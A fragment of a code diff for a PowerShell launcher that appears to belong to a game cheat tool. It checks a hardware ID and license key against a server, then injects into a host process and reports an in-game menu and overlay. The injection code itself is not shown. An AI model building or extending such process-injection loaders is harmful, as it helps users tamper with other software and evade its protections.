+                if ([Kurkuri.Native]::IsAlive()) { $seen = $true; break }
+            }
+            if (-not $seen) { Write-Err 'window did not appear'; return }
+            for ($i = 0; $i -lt 240; $i++) {
+                Start-Sleep -Milliseconds 250
+                if (-not [Kurkuri.Native]::IsAlive()) { break }
+            }
+        } catch {
+            Fail $_.Exception.Message
+        }
+        return
+    }
+
+    try {
+        $script:Hwid = Get-LocalHwid
+    } catch {
+        Fail ("cannot compute hwid: {0}" -f $_.Exception.Message)
+        return
+    }
+
+    Write-Info 'connecting to license server...'
+    $lic = Get-License $LicUrl
+    if ($null -eq $lic) { Fail 'license server unreachable - try again'; return }
+    Write-Ok 'license server ready'
+
+    $key = Read-LoginKey $lic
+    if (-not $key) { Fail 'login cancelled'; return }
+
+    $state = Get-KeyState $script:KeyHash $lic
+    if ($state -ne 'ok') { Fail 'key is no longer valid'; return }
+    Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint 'welcome back' 'C2CEE6') + (Paint ("  hwid {0}" -f $script:Hwid.Substring(0, 16)) '4D72B9'))
+
+    Write-Info 'injecting...'
+    $ok = Start-HostProcess
+    if (-not $ok) {
+        Fail 'injection failed'
+        return
+    }
+    Write-Ok 'injected - insert = menu, f8 = overlay'
+    Clear-LauncherConsole
+}
+
+if ($env:Z1 -eq '1') {
+    Host-Main
+} else {
+    Main-Launcher
 }
